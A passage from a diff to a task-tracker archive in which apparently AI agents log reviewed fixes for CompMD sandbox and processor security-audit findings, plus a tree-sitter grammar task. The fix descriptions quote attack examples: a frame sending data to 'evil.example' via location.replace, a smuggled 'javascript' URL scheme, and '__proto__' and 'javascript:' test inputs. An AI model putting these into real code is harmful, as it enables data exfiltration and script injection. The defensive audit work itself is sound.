@@ -1,6 +1,6 @@
 {
   "meta": {
-    "archived_at": "2026-12-08T18:11:23Z",
+    "archived_at": "2026-12-09T08:31:15Z",
     "format": 2
   },
   "tasks": [
@@ -20943,6 +20943,1344 @@
       ],
       "completed_at": "2026-11-24T17:43:18Z",
       "completed_by": "claude:e419ca2a"
+    },
+    {
+      "id": "01a1ebb5-4120-7007-85a3-68f1c63d6537",
+      "name": "A tree-sitter grammar",
+      "type": "feature",
+      "priority": "P2",
+      "description": "Asked by the user (2026-11-16): a tree-sitter grammar for CompMD, so editors can highlight and fold it.\n\n## First, a design shown to the user\n\n- How it sits on a Markdown grammar (CompMD is CommonMark + GFM): its own grammar, or injections on an existing tree-sitter Markdown grammar.\n- What it covers: frontmatter and the `md` key, blocks (`:::`), inline components, interpolation (`{{…}}`) with CEL inside, the fences of component definitions with their languages injected, and the opt-in syntax.\n- Where it lives and how it's published (npm and crates.io, as tree-sitter grammars are), and which editors to try it in.\n\n## Then\n\nBuild it, with tests from the spec's examples and test suite, so it parses what the spec says.\n\n## Notes\n\nEach push needs the user's go.\n\n## From earlier work\n\n- A first design (`docs/tree-sitter.md`, compmd `b8809c7`: two grammars extending tree-sitter-markdown's by inheritance, its C scanner copied with CompMD's lines, CEL injected from a small tree-sitter-cel, queries for highlight, fold, inject and textobjects, tests from the spec and the conformance set, in `tree-sitter/`, published to npm and crates.io) was replaced by the combined editor-support design, `docs/editor-support.md`. Build what that design says.\n- Editors: VS Code, Neovim, Helix, Zed and Emacs, as the editor-support design decides.\n- From CMD-37: a ` ```compmd ` block with `render=output` or `both` is an example (spec §7.8), a CompMD document of its own: inject CompMD into its text, as into a definition fence's. Its param list is a rendered block's (`render`, the common params, `class`, `id`).\n",
+      "requirements": [],
+      "use_cases": [],
+      "status": "done",
+      "dependencies": [],
+      "files": [],
+      "created_at": "2026-11-17T22:51:26Z",
+      "updated_at": "2026-11-25T05:55:31Z",
+      "created_by": "Hakan Serce",
+      "updated_by": "claude:89a77ee9",
+      "sprint_history": [
+        {
+          "sprint": "Editor support",
+          "from": "2026-11-17T22:51:26Z",
+          "to": "2026-11-20T10:26:02Z"
+        },
+        {
+          "sprint": "Editors 1: Neovim, Helix and Emacs",
+          "from": "2026-11-20T10:26:02Z"
+        }
+      ],
+      "sprint": "Editors 1: Neovim, Helix and Emacs",
+      "number": 20,
+      "started_at": "2026-11-25T03:54:44Z",
+      "started_by": "claude:89a77ee9",
+      "commit": "ddacd8150f757419a227aa3313fdbf5ca52d6e37",
+      "code_reviews": [
+        {
+          "id": "01a21140-7998-75b9-b1c6-f7d16a7d9e48",
+          "ref": "CR-133"
+        }
+      ],
+      "review_requested_at": "2026-11-25T05:49:27Z",
+      "notes": [
+        {
+          "at": "2026-11-25T05:49:27Z",
+          "kind": "review",
+          "text": "CR-133: A tree-sitter grammar",
+          "by": "claude:89a77ee9"
+        },
+        {
+          "at": "2026-11-25T05:55:19Z",
+          "kind": "note",
+          "text": "Approved: in CR-133 (round 1)",
+          "by": "Hakan Serce"
+        },
+        {
+          "at": "2026-11-25T05:55:31Z",
+          "kind": "outcome",
+          "text": "The tree-sitter grammar in comp-markdown/compmd-grammars (de9d584): block, inline and CEL grammars, queries, npm and crates.io bindings, the shared syntax and test set, CI. Reviewed in CR-133.",
+          "by": "claude:89a77ee9"
+        }
+      ],
+      "reviews": [
+        {
+          "from": "2026-11-25T05:49:27Z",
+          "to": "2026-11-25T05:55:19Z",
+          "outcome": "approved"
+        }
+      ],
+      "completed_at": "2026-11-25T05:55:31Z",
+      "completed_by": "claude:89a77ee9"
+    },
+    {
+      "id": "01a1f7b7-53d9-7730-bb1c-8cd7c96932d9",
+      "name": "Design: closing the sandbox's boundary gaps",
+      "type": "docs",
+      "priority": "P0",
+      "labels": [
+        "audit",
+        "security",
+        "sandbox"
+      ],
+      "description": "Settle, with the maintainer, how the sandbox closes the gaps of [the audit](docs/codebase-audit.md) S1, S2, S3, S16, S17, S18, B7 and B8, then write the decisions into [the sandbox's design](docs/running-components-in-the-sandbox.md) and [its protocol](docs/sandbox-protocol.md) before any code changes. The points are coupled: what a frame is sent depends on who it is for, and when a frame is believed depends on how it was made.\n\n## Points to settle\n- **S1, a frame that navigates itself:** the parent says hello only for a load it started; any other `load` fails the frame and shows the fallback. Whether the host page's `frame-src` becomes a stated requirement, and whether `runCheck` probes it.\n- **S2, code per pack:** `ComponentCode` carries its pack (or a trust key), and a permissive frame gets only its own pack's permissive code plus strict code; another pack's permissive component there is `not-here`.\n- **S3, B8, correlation:** compile, image and host requests matched by numeric id, with a timeout each; a superseded request is rejected; only a matched answer is cached.\n- **S16, frame mode's `set`:** own keys only, and whether a page frame may set any document input or only bound ones.\n- **S17, `link`:** checked with `safeUrl` in the parent, and the docs say its URL and timing are untrusted.\n- **S18:** whether a frame refuses to start unless `self.origin === \"null\"`, and whether the `sandbox` header becomes a MUST.\n- **B7:** trust and print keyed by a component's entry (example scope included), not its name.\n- **B8:** one reload rule for page, use and compile frames; a version mismatch answered so the parent reports `version`.\n\n## Done when\nThe design and the protocol doc lead with these decisions, the protocol doc's message tables match `src/protocol/messages.ts` (audit I1), and the follow-up tasks below match what was decided (update them with `atm task edit`).",
+      "requirements": [],
+      "use_cases": [],
+      "status": "done",
+      "dependencies": [],
+      "files": [
+        "docs/running-components-in-the-sandbox.md",
+        "docs/sandbox-protocol.md"
+      ],
+      "created_at": "2026-11-20T06:49:09Z",
+      "updated_at": "2026-11-24T20:20:37Z",
+      "created_by": "Hakan Serce",
+      "updated_by": "claude:e419ca2a",
+      "sprint_history": [
+        {
+          "sprint": "Audit - Nov19",
+          "from": "2026-11-20T06:49:09Z"
+        }
+      ],
+      "sprint": "Audit - Nov19",
+      "with": "user",
+      "number": 269,
+      "started_at": "2026-11-24T20:05:54Z",
+      "started_by": "claude:e419ca2a",
+      "commit": "111820e5e588481aa82960dd98f7aa13b03f7dc1",
+      "code_reviews": [
+        {
+          "id": "01a20f34-59ed-74f0-876a-c6de9579f3e9",
+          "ref": "CR-121"
+        }
+      ],
+      "review_requested_at": "2026-11-24T20:16:59Z",
+      "notes": [
+        {
+          "at": "2026-11-24T20:16:59Z",
+          "kind": "review",
+          "text": "CR-121: Closing the sandbox boundary gaps: the decisions",
+          "by": "claude:e419ca2a"
+        },
+        {
+          "at": "2026-11-24T20:20:20Z",
+          "kind": "note",
+          "text": "Approved: in CR-121 (round 1)",
+          "by": "Hakan Serce"
+        },
+        {
+          "at": "2026-11-24T20:20:37Z",
+          "kind": "outcome",
+          "text": "Approved in CR-121: decision 10 of the sandbox design, protocol decisions 5 to 7, the hosting requirements, and the five follow-up tasks updated.",
+          "by": "claude:e419ca2a"
+        }
+      ],
+      "reviews": [
+        {
+          "from": "2026-11-24T20:16:59Z",
+          "to": "2026-11-24T20:20:20Z",
+          "outcome": "approved"
+        }
+      ],
+      "completed_at": "2026-11-24T20:20:37Z",
+      "completed_by": "claude:e419ca2a"
+    },
+    {
+      "id": "01a1f7b7-53d9-7730-bb1c-8cd8e8485171",
+      "name": "Decide the audit's spec questions",
+      "type": "docs",
+      "priority": "P1",
+      "labels": [
+        "audit",
+        "spec"
+      ],
+      "description": "Five findings of [the audit](docs/codebase-audit.md) need the spec to say something it doesn't. Settle each with the maintainer, then change the spec (with its changelog entry under `### Unreleased` and conformance cases), or record why not.\n\n- **A release's own name (S4, processor side):** a processor refuses a pack release whose `package.json` `name` isn't the imported pack's name (§6.4), so a release can't arrive under another pack's name.\n- **A nesting limit (S9):** a maximum depth for the document tree and for expansion, with a diagnostic, so a deep document is refused instead of overflowing the stack (§8.5 says expansion always terminates).\n- **W109 (S28):** §8.1 says interpolation never produces a URL's scheme, but its second sentence checks only a URL that starts with one; `[x](java{{md.input.s}})` gets no warning.\n- **Work, not only nodes (S5):** whether F034's limit counts iterations and invocations as well as nodes made (§8.5).\n- **Authors' classes and ids (S31):** whether `class` and `id` params stay as written on the host's page, or are prefixed or filtered (§15).\n\n## Done when\nEach point is in the spec or recorded as declined, and the processor tasks that depend on it say what was decided.",
+      "requirements": [],
+      "use_cases": [],
+      "status": "done",
+      "dependencies": [],
+      "files": [
+        "spec/compmd-spec-v1.md",
+        "spec/CHANGELOG.md",
+        "conformance/"
+      ],
+      "created_at": "2026-11-20T06:49:09Z",
+      "updated_at": "2026-11-24T18:44:25Z",
+      "created_by": "Hakan Serce",
+      "updated_by": "claude:e419ca2a",
+      "sprint_history": [
+        {
+          "sprint": "Audit - Nov19",
+          "from": "2026-11-20T06:49:09Z"
+        }
+      ],
+      "sprint": "Audit - Nov19",
+      "with": "user",
+      "number": 270,
+      "started_at": "2026-11-24T18:00:47Z",
+      "started_by": "claude:e419ca2a",
+      "commit": "0e39d9b39e33f879cb0d438fd2a1759f046b7037",
+      "code_reviews": [
+        {
+          "id": "01a20ed9-9a13-73b0-9565-1c1c7cb58233",
+          "ref": "CR-118"
+        }
+      ],
+      "review_requested_at": "2026-11-24T18:37:51Z",
+      "notes": [
+        {
+          "at": "2026-11-24T18:37:51Z",
+          "kind": "review",
+          "text": "CR-118: The audit spec questions, decided",
+          "by": "claude:e419ca2a"
+        },
+        {
+          "at": "2026-11-24T18:44:15Z",
+          "kind": "note",
+          "text": "Approved: in CR-118 (round 1)",
+          "by": "Hakan Serce"
+        },
+        {
+          "at": "2026-11-24T18:44:25Z",
+          "kind": "outcome",
+          "text": "Approved in CR-118: S4, S5, S9 (F038), S28 and S31 in the spec, changelog and guides; CMD-279 and CMD-282 updated.",
+          "by": "claude:e419ca2a"
+        }
+      ],
+      "reviews": [
+        {
+          "from": "2026-11-24T18:37:51Z",
+          "to": "2026-11-24T18:44:15Z",
+          "outcome": "approved"
+        }
+      ],
+      "completed_at": "2026-11-24T18:44:25Z",
+      "completed_by": "claude:e419ca2a"
+    },
+    {
+      "id": "01a1f7b7-53d9-7730-bb1c-8cd9f26371ae",
+      "name": "Sandbox: a frame that navigates itself is failed, not admitted again",
+      "type": "bugfix",
+      "priority": "P0",
+      "labels": [
+        "audit",
+        "security",
+        "sandbox"
+      ],
+      "description": "Audit S1 and B8 ([the audit](docs/codebase-audit.md)), as [the sandbox's design](docs/running-components-in-the-sandbox.md), decision 10, and [its protocol](docs/sandbox-protocol.md), decision 5, now say (CMD-269, revised with the maintainer while starting this task).\n\nA strict frame can navigate itself (`location.replace(\"https://evil.example/?\" + data)`). The data in the URL is stopped only by the host page's `frame-src`. What the sandbox must stop is admitting what loads next: `frameUse` says hello on every `load` (`npm-packages/sandbox/src/use.ts`), so the foreign page is given a port, the code, the part with the document's inputs, and `host`. The page and compile frames say hello once (`pages.ts`, `host/runtime.ts`), so they admit nothing, but a second load leaves them hung until the ping's timeout.\n\n## Decided\n- A parent says `hello` only after a load it started, by giving the frame its `src`.\n- **A use frame**, on a load it didn't start (a self-navigation, or its element moved, which the parent can't tell apart), gives nothing to what loaded and sets its `src` again, then connects after that load as today. Three such loads within 10 s fail the frame: removed, its fallback shown (W118). (Not \"with no `ready` between them\", as first written: a restarted frame says `ready` before its code navigates again, so that never stops a loop.)\n- **The page and compile frames** are greeted once. A second load fails them at once, with an error. No replay.\n- A frame whose `ready` names another sandbox version is reported with the reason `version`, not as unloaded.\n- The host's page MUST have `frame-src` naming the frames' origin (docs/hosting.md, decision 10), and `runCheck` probes for it.\n\n## Change\n- A small helper that makes a frame (the `sandbox` and `allow` attributes) and tells a load it started from any other, used by `frameUse`, `framePage` and the compile frame.\n- Reloads no longer leak a channel and a `serveHost` listener in `#frameEvents`.\n- The `version` reason; `runCheck`'s self-navigation probe.\n\n## Tests\nBrowser tests in Chrome and WebKit:\n- a strict use frame that navigates itself gets no second hello on what loaded, and is back on its own document; one that keeps navigating shows its fallback;\n- a use frame whose element is moved boots again and draws;\n- a page frame that navigates itself fails with an error;\n- `runCheck` fails on a page without `frame-src`.\n",
+      "requirements": [],
+      "use_cases": [],
+      "status": "done",
+      "dependencies": [
+        "01a1f7b7-53d9-7730-bb1c-8cd7c96932d9"
+      ],
+      "files": [
+        "npm-packages/sandbox/src/use.ts",
+        "npm-packages/sandbox/src/pages.ts",
+        "npm-packages/sandbox/src/host/runtime.ts",
+        "npm-packages/sandbox/test/strict.test.ts"
+      ],
+      "created_at": "2026-11-20T06:49:09Z",
+      "updated_at": "2026-11-24T22:20:44Z",
+      "created_by": "Hakan Serce",
+      "updated_by": "claude:e419ca2a",
+      "sprint_history": [
+        {
+          "sprint": "Audit - Nov19",
+          "from": "2026-11-20T06:49:09Z"
+        }
+      ],
+      "sprint": "Audit - Nov19",
+      "number": 271,
+      "started_at": "2026-11-24T20:20:37Z",
+      "started_by": "claude:e419ca2a",
+      "commit": "2a897df3e42a32fd9ce645dd79b120aed42d2d32",
+      "code_reviews": [
+        {
+          "id": "01a20f5a-1a50-710e-b1b4-21434323393d",
+          "ref": "CR-122"
+        }
+      ],
+      "review_requested_at": "2026-11-24T20:58:13Z",
+      "notes": [
+        {
+          "at": "2026-11-24T20:58:13Z",
+          "kind": "review",
+          "text": "CR-122: A frame that navigates itself is not admitted again",
+          "by": "claude:e419ca2a"
+        },
+        {
+          "at": "2026-11-24T22:20:26Z",
+          "kind": "note",
+          "text": "Approved: in CR-122 (round 1)",
+          "by": "Hakan Serce"
+        },
+        {
+          "at": "2026-11-24T22:20:44Z",
+          "kind": "outcome",
+          "text": "Approved in CR-122: only a load the parent started is greeted; a use frame is reloaded, failing after three in 10 s; page and compile frames fail at once; runCheck probes frame-src.",
+          "by": "claude:e419ca2a"
+        }
+      ],
+      "reviews": [
+        {
+          "from": "2026-11-24T20:58:13Z",
+          "to": "2026-11-24T22:20:26Z",
+          "outcome": "approved"
+        }
+      ],
+      "completed_at": "2026-11-24T22:20:44Z",
+      "completed_by": "claude:e419ca2a"
+    },
+    {
+      "id": "01a1f7b7-53d9-7730-bb1c-8cdabf3508ee",
+      "name": "Sandbox: a permissive frame gets only its own pack's code",
+      "type": "bugfix",
+      "priority": "P0",
+      "labels": [
+        "audit",
+        "security",
+        "sandbox"
+      ],
+      "description": "Audit S2 and B7 ([the audit](docs/codebase-audit.md)), as [the sandbox's design](docs/running-components-in-the-sandbox.md), decision 10, and [its protocol](docs/sandbox-protocol.md), decision 7, now say (CMD-269).\n\n`HostRuntime.#frame` gives a frame `codeFor(this.#code, level)`, every component at or below its level, and the frame imports all of it (`npm-packages/sandbox/src/frame/runtime.ts`). So a document using permissive packs A and B runs B's code in A's frame, with A's network and `host`, against spec §15. Trust and print are also keyed by name only (`host/runtime.ts` `set`), so a document's `chart` and an example's `chart` overwrite each other.\n\n## Decided\n- `ComponentCode` carries its `pack`. Protocol version 4, with CMD-273's ids.\n- A permissive frame is sent its own pack's permissive code and the strict code. Another pack's permissive component there comes without code, and its uses render as `not-here`.\n- Trust and `print` are keyed by the component's entry (`entryOf`), as its code is.\n\n## Change\nAs decided, in `host/runtime.ts`, `frame/runtime.ts`, `mounts.ts` and `protocol/messages.ts`, with `protocol.schema.json`.\n\n## Tests\n- Two permissive packs with different `network`, used in one document: each frame loads only its own pack's module (a module's top level that records where it ran), and B's use in A's slot shows its fallback as `not-here`.\n- A document `chart` and an example `chart` of different trust each keep theirs.\n",
+      "requirements": [],
+      "use_cases": [],
+      "status": "done",
+      "dependencies": [
+        "01a1f7b7-53d9-7730-bb1c-8cd7c96932d9"
+      ],
+      "files": [
+        "npm-packages/sandbox/src/host/runtime.ts",
+        "npm-packages/sandbox/src/frame/runtime.ts",
+        "npm-packages/sandbox/src/mounts.ts",
+        "npm-packages/sandbox/src/protocol/messages.ts"
+      ],
+      "created_at": "2026-11-20T06:49:09Z",
+      "updated_at": "2026-11-24T22:47:24Z",
+      "created_by": "Hakan Serce",
+      "updated_by": "claude:89a77ee9",
+      "sprint_history": [
+        {
+          "sprint": "Audit - Nov19",
+          "from": "2026-11-20T06:49:09Z"
+        }
+      ],
+      "sprint": "Audit - Nov19",
+      "number": 272,
+      "started_at": "2026-11-24T22:21:27Z",
+      "started_by": "claude:e419ca2a",
+      "commit": "32b92abaadc855a1a00b26199f3ea50ed4d44aa4",
+      "code_reviews": [
+        {
+          "id": "01a20f7a-1bc0-72f6-9d60-3309752828e2",
+          "ref": "CR-123"
+        }
+      ],
+      "notes": [
+        {
+          "at": "2026-11-24T21:33:10Z",
+          "kind": "review",
+          "text": "CR-123: A permissive frame gets only its own pack code",
+          "by": "claude:e419ca2a"
+        },
+        {
+          "at": "2026-11-24T22:20:31Z",
+          "kind": "note",
+          "text": "Approved: in CR-123 (round 1)",
+          "by": "Hakan Serce"
+        },
+        {
+          "at": "2026-11-24T22:21:50Z",
+          "kind": "review",
+          "text": "Approved in CR-123 (round 1); the loop claimed it back with nothing left to do. Nothing new to check.",
+          "by": "claude:e419ca2a"
+        },
+        {
+          "at": "2026-11-24T22:47:17Z",
+          "kind": "note",
+          "text": "Approved",
+          "by": "claude:89a77ee9"
+        },
+        {
+          "at": "2026-11-24T22:47:24Z",
+          "kind": "outcome",
+          "text": "Approved: a permissive frame gets only its own pack code (CR-123).",
+          "by": "claude:89a77ee9"
+        }
+      ],
+      "reviews": [
+        {
+          "from": "2026-11-24T21:33:10Z",
+          "to": "2026-11-24T22:20:31Z",
+          "outcome": "approved"
+        },
+        {
+          "from": "2026-11-24T22:21:50Z",
+          "to": "2026-11-24T22:47:17Z",
+          "outcome": "approved"
+        }
+      ],
+      "review_requested_at": "2026-11-24T22:21:50Z",
+      "completed_at": "2026-11-24T22:47:24Z",
+      "completed_by": "claude:89a77ee9"
+    },
+    {
+      "id": "01a1f7b7-53d9-7730-bb1c-8cdb963a2c49",
+      "name": "Sandbox: requests matched to their answers by id, with a timeout",
+      "type": "bugfix",
+      "priority": "P0",
+      "labels": [
+        "audit",
+        "security",
+        "sandbox",
+        "refactor"
+      ],
+      "description": "Audit S3 and B8 ([the audit](docs/codebase-audit.md)), as [the sandbox's protocol](docs/sandbox-protocol.md), decision 6, now says (CMD-269, narrowed with the maintainer while starting this task).\n\n`connectCompiler` kept pending requests by component name (`npm-packages/sandbox/src/protocol/compiler.ts`). A document and one of its examples can define a component of one name, and both are compiled at once. One request then got the other's code, which `compiledWith` cached under the wrong source's key, and the other never settled, so the view never rendered. The compile frame also had no timeout after `ready`.\n\n## Decided\n- `compile`, `compiled` and `failed` carry an `id`, the host's own count (protocol version 4, with CMD-272's `pack`). An answer settles only the request with its `id`, and one with no request waiting is dropped.\n- A compile not answered within 30 s of the host's awake time fails, and its component's uses show their fallbacks. The compile frame isn't pinged: this stands for it.\n- **Not done, as first written, since it fixes nothing ids on compiles don't:**\n  - ids on `image` and `fetched`: the same URL wants the same file, and only the host's page answers;\n  - a newer request rejecting an older one;\n  - a shared request/answer helper, which would have had one user.\n- `host` calls (`host-api.ts`) are already matched by id and get no timeout.\n\n## Tests\n- Two compiles of one name each get their own code, answered out of order.\n- An answer with an unknown `id` is dropped.\n- A compile that never answers fails after the timeout.\n- A document and an example defining one name both render, in frame and host mode.\n",
+      "requirements": [],
+      "use_cases": [],
+      "status": "done",
+      "dependencies": [
+        "01a1f7b7-53d9-7730-bb1c-8cd7c96932d9"
+      ],
+      "files": [
+        "npm-packages/sandbox/src/protocol/compiler.ts",
+        "npm-packages/sandbox/src/protocol/frame-end.ts",
+        "npm-packages/sandbox/src/host-api.ts",
+        "npm-packages/sandbox/src/compiled-cache.ts"
+      ],
+      "created_at": "2026-11-20T06:49:09Z",
+      "updated_at": "2026-11-24T22:21:00Z",
+      "created_by": "Hakan Serce",
+      "updated_by": "claude:e419ca2a",
+      "sprint_history": [
+        {
+          "sprint": "Audit - Nov19",
+          "from": "2026-11-20T06:49:09Z"
+        }
+      ],
+      "sprint": "Audit - Nov19",
+      "number": 273,
+      "started_at": "2026-11-24T21:33:16Z",
+      "started_by": "claude:e419ca2a",
+      "commit": "1cd40ac6f540fc6a06d827d97cf4cf9b46aee98b",
+      "code_reviews": [
+        {
+          "id": "01a20f97-4f1d-769a-abc2-f1cf7a8fb213",
+          "ref": "CR-124"
+        }
+      ],
+      "review_requested_at": "2026-11-24T22:05:04Z",
+      "notes": [
+        {
+          "at": "2026-11-24T22:05:04Z",
+          "kind": "review",
+          "text": "CR-124: Compile requests matched by id, with a timeout",
+          "by": "claude:e419ca2a"
+        },
+        {
+          "at": "2026-11-24T22:20:38Z",
+          "kind": "note",
+          "text": "Approved: in CR-124 (round 1)",
+          "by": "Hakan Serce"
+        },
+        {
+          "at": "2026-11-24T22:21:00Z",
+          "kind": "outcome",
+          "text": "Approved in CR-124: compile requests matched by id, each failing after 30 s; protocol version 4.",
+          "by": "claude:e419ca2a"
+        }
+      ],
+      "reviews": [
+        {
+          "from": "2026-11-24T22:05:04Z",
+          "to": "2026-11-24T22:20:38Z",
+          "outcome": "approved"
+        }
+      ],
+      "completed_at": "2026-11-24T22:21:00Z",
+      "completed_by": "claude:e419ca2a"
+    },
+    {
+      "id": "01a1f7b7-53d9-7730-bb1c-8cdcc53abb15",
+      "name": "Sandbox: every message from a frame checked by one table",
+      "type": "refactor",
+      "priority": "P1",
+      "labels": [
+        "audit",
+        "security",
+        "sandbox",
+        "refactor"
+      ],
+      "description": "Audit S16, S17 and the shape checks of S28 ([the audit](docs/codebase-audit.md)), as [the sandbox's design](docs/running-components-in-the-sandbox.md), decision 10, and [its protocol](docs/sandbox-protocol.md), decision 7, now say (CMD-269, narrowed to the threats while starting this task).\n\n## Decided\n- **`set`, frame mode included:** only an input that is an own key of the document's inputs (`Object.hasOwn`) and that some use in the trees and splices sent binds (`PageInputs`), as host mode checks a use frame's `set`. Before, it was `input in inputs` (`npm-packages/sandbox/src/pages.ts`).\n- **`link`:** a string, through `safeUrl(url, schemes)` in the parent (`protocol/parent-end.ts`); `@compmd/render` exports `safeUrl`. `ViewEvents.link`'s doc says the URL and its timing come from the frame's code, so the host shows the reader the URL before anything opens.\n- **`pong`:** a whole number with `answered < n <= sent`.\n- **`error`, `rendered`, `size` and `serveHost`'s calls** checked before use, and a reported size kept from 0 to `MAX_SIZE`.\n- **Not done, as first written:** one guard table per direction, with the unions and `isMessage` derived from it (audit A1). It tidies the code but fixes no threat: each message is checked where it is read.\n\n## Tests\nFrom a fake frame's port:\n- `set` of `__proto__` is refused, and so is a page frame's `set` of a declared input no use binds;\n- `link` with `javascript:` is dropped;\n- `pong {n: Infinity}` doesn't stop a hung frame being reported;\n- a malformed `error` reaches no host callback.\n",
+      "requirements": [],
+      "use_cases": [],
+      "status": "done",
+      "dependencies": [
+        "01a1f7b7-53d9-7730-bb1c-8cd7c96932d9"
+      ],
+      "files": [
+        "npm-packages/sandbox/src/protocol/messages.ts",
+        "npm-packages/sandbox/src/protocol/parent-end.ts",
+        "npm-packages/sandbox/src/pages.ts",
+        "npm-packages/sandbox/src/host-api.ts",
+        "npm-packages/sandbox/src/use.ts"
+      ],
+      "created_at": "2026-11-20T06:49:09Z",
+      "updated_at": "2026-11-24T22:44:40Z",
+      "created_by": "Hakan Serce",
+      "updated_by": "claude:89a77ee9",
+      "sprint_history": [
+        {
+          "sprint": "Audit - Nov19",
+          "from": "2026-11-20T06:49:09Z"
+        }
+      ],
+      "sprint": "Audit - Nov19",
+      "number": 274,
+      "started_at": "2026-11-24T22:07:48Z",
+      "started_by": "claude:e419ca2a",
+      "commit": "87a2b7f4526d5d6ea57f094fed6a07e173460f9a",
+      "code_reviews": [
+        {
+          "id": "01a20fae-4b5b-77f1-bae7-b999266bae99",
+          "ref": "CR-125"
+        }
+      ],
+      "review_requested_at": "2026-11-24T22:30:10Z",
+      "notes": [
+        {
+          "at": "2026-11-24T22:30:10Z",
+          "kind": "review",
+          "text": "CR-125: What a frame sends is checked before the parent acts on it",
+          "by": "claude:e419ca2a"
+        },
+        {
+          "at": "2026-11-24T22:43:36Z",
+          "kind": "note",
+          "text": "Approved: in CR-125 (round 1)",
+          "by": "Hakan Serce"
+        },
+        {
+          "at": "2026-11-24T22:44:40Z",
+          "kind": "outcome",
+          "text": "CR-125 approved: every message from a frame is checked by one table before the parent acts on it.",
+          "by": "claude:89a77ee9"
+        }
+      ],
+      "reviews": [
+        {
+          "from": "2026-11-24T22:30:10Z",
+          "to": "2026-11-24T22:43:36Z",
+          "outcome": "approved"
+        }
+      ],
+      "completed_at": "2026-11-24T22:44:40Z",
+      "completed_by": "claude:89a77ee9"
+    },
+    {
+      "id": "01a1f7b7-53d9-7730-bb1c-8cded576cded",
+      "name": "Sandbox: the frame runtime starts only in a sandboxed frame",
+      "type": "bugfix",
+      "priority": "P1",
+      "labels": [
+        "audit",
+        "security",
+        "sandbox"
+      ],
+      "description": "Audit S18 ([the audit](docs/codebase-audit.md)), as [the sandbox's design](docs/running-components-in-the-sandbox.md), decision 10 and Q3, and [hosting](docs/hosting.md), H2, now say (CMD-269).\n\nThe frame runtime believes its parent (`npm-packages/sandbox/src/frame/runtime.ts`, the hello listener). Served without `Content-Security-Policy: sandbox allow-scripts`, any site can embed `strict.html` without a `sandbox` attribute and run code in the origin that serves it. GitHub Pages ignores `_headers`, so the project's own site serves the frames that way.\n\n## Decided\n- The frame runtime refuses to start unless `self.origin === \"null\"`, whatever headers served it.\n- Where the host can set headers, it MUST serve the frame documents with `Content-Security-Policy: sandbox allow-scripts`. The runtime's check is what holds where it can't, such as Pages.\n\n## Change\n- The runtime check, saying why in the console.\n- The sandbox README and the hosting guide make the header a MUST where headers can be set.\n- `runCheck` reports a frame document served without the header.\n- The website keeps its frames on Pages, safe by the runtime's check. Whether it moves them to a host that honours `_headers` is a follow-up task, if wanted.\n\n## Tests\n- A frame document loaded in an iframe without `sandbox` doesn't answer hello.\n- The existing frames still start.\n",
+      "requirements": [],
+      "use_cases": [],
+      "status": "done",
+      "dependencies": [
+        "01a1f7b7-53d9-7730-bb1c-8cd7c96932d9"
+      ],
+      "files": [
+        "npm-packages/sandbox/src/frame/runtime.ts",
+        "npm-packages/sandbox/README.md"
+      ],
+      "created_at": "2026-11-20T06:49:09Z",
+      "updated_at": "2026-11-24T22:45:53Z",
+      "created_by": "Hakan Serce",
+      "updated_by": "claude:89a77ee9",
+      "sprint_history": [
+        {
+          "sprint": "Audit - Nov19",
+          "from": "2026-11-20T06:49:09Z"
+        }
+      ],
+      "sprint": "Audit - Nov19",
+      "number": 276,
+      "started_at": "2026-11-24T22:30:25Z",
+      "started_by": "claude:e419ca2a",
+      "commit": "a015d9675a52c4fdabf3b38137298098a5d519a6",
+      "code_reviews": [
+        {
+          "id": "01a20fbb-5429-75d5-948c-3f627b7f9a80",
+          "ref": "CR-126"
+        }
+      ],
+      "review_requested_at": "2026-11-24T22:44:24Z",
+      "notes": [
+        {
+          "at": "2026-11-24T22:44:24Z",
+          "kind": "review",
+          "text": "CR-126: The frame runtime starts only in a sandboxed frame",
+          "by": "claude:e419ca2a"
+        },
+        {
+          "at": "2026-11-24T22:44:48Z",
+          "kind": "note",
+          "text": "Approved: in CR-126 (round 1)",
+          "by": "Hakan Serce"
+        },
+        {
+          "at": "2026-11-24T22:45:53Z",
+          "kind": "outcome",
+          "text": "CR-126 approved: the frame runtime starts only in a sandboxed frame.",
+          "by": "claude:89a77ee9"
+        }
+      ],
+      "reviews": [
+        {
+          "from": "2026-11-24T22:44:24Z",
+          "to": "2026-11-24T22:44:48Z",
+          "outcome": "approved"
+        }
+      ],
+      "completed_at": "2026-11-24T22:45:53Z",
+      "completed_by": "claude:89a77ee9"
+    },
+    {
+      "id": "01a1f7b7-53d9-7730-bb1c-8ce116f0c508",
+      "name": "Processor: expansion counts work, not only nodes made",
+      "type": "bugfix",
+      "priority": "P0",
+      "labels": [
+        "audit",
+        "security",
+        "processor"
+      ],
+      "description": "Audit S5, S8, the slot point of B8's list, R2 and A7 ([the audit](docs/codebase-audit.md)), as §8.5 now says (CMD-270).\n\nOnly `Expander::made` counts against the limit (`crates/processor/src/expand.rs`), so `each` loops and `display=contents` invocations that make no node never stop: five nested `each` over 100 items run 10^10 times. Each example has its own limit (`processor/examples.rs`), so N examples give N times the limit. Slot placement loops a template without `expanding` (`expand/text.rs`).\n\n## Decided (§8.5, \"Work\")\n- A work limit separate from the 100,000 nodes: every processor does up to 1,000,000 iterations of `each` and template slots and invocations of components in one expansion; beyond, F034 at the `each`, template slot or invocation that crossed it, recovered as F034 is today.\n- Examples count toward their document's limits (nodes and work), not limits of their own.\n\n## Change\nOne `iterate` helper for `each`, `rendered_slot` and `slot` that charges each iteration, and a charge per invocation in `expanding`, against the work limit, reported as F034. Examples get what remains of the document's limits and count against them.\n\n## Tests\nNested empty `each` loops and a doubling chain of `display=contents` definitions end with F034 quickly; many examples together hit the limit; existing F034 cases still pass; a conformance case for the work limit.\n",
+      "requirements": [],
+      "use_cases": [],
+      "status": "done",
+      "dependencies": [
+        "01a1f7b7-53d9-7730-bb1c-8cd8e8485171"
+      ],
+      "files": [
+        "crates/processor/src/expand.rs",
+        "crates/processor/src/expand/flow.rs",
+        "crates/processor/src/expand/components.rs",
+        "crates/processor/src/expand/text.rs",
+        "crates/processor/src/processor/examples.rs"
+      ],
+      "created_at": "2026-11-20T06:49:09Z",
+      "updated_at": "2026-11-24T19:30:32Z",
+      "created_by": "Hakan Serce",
+      "updated_by": "claude:e419ca2a",
+      "sprint_history": [
+        {
+          "sprint": "Audit - Nov19",
+          "from": "2026-11-20T06:49:09Z"
+        }
+      ],
+      "sprint": "Audit - Nov19",
+      "number": 279,
+      "started_at": "2026-11-24T18:44:26Z",
+      "started_by": "claude:e419ca2a",
+      "commit": "06bf37f59a09becd4ee90c629798a2d4f75b7a4d",
+      "code_reviews": [
+        {
+          "id": "01a20ef8-c8fc-7225-a763-10e67432979a",
+          "ref": "CR-119"
+        }
+      ],
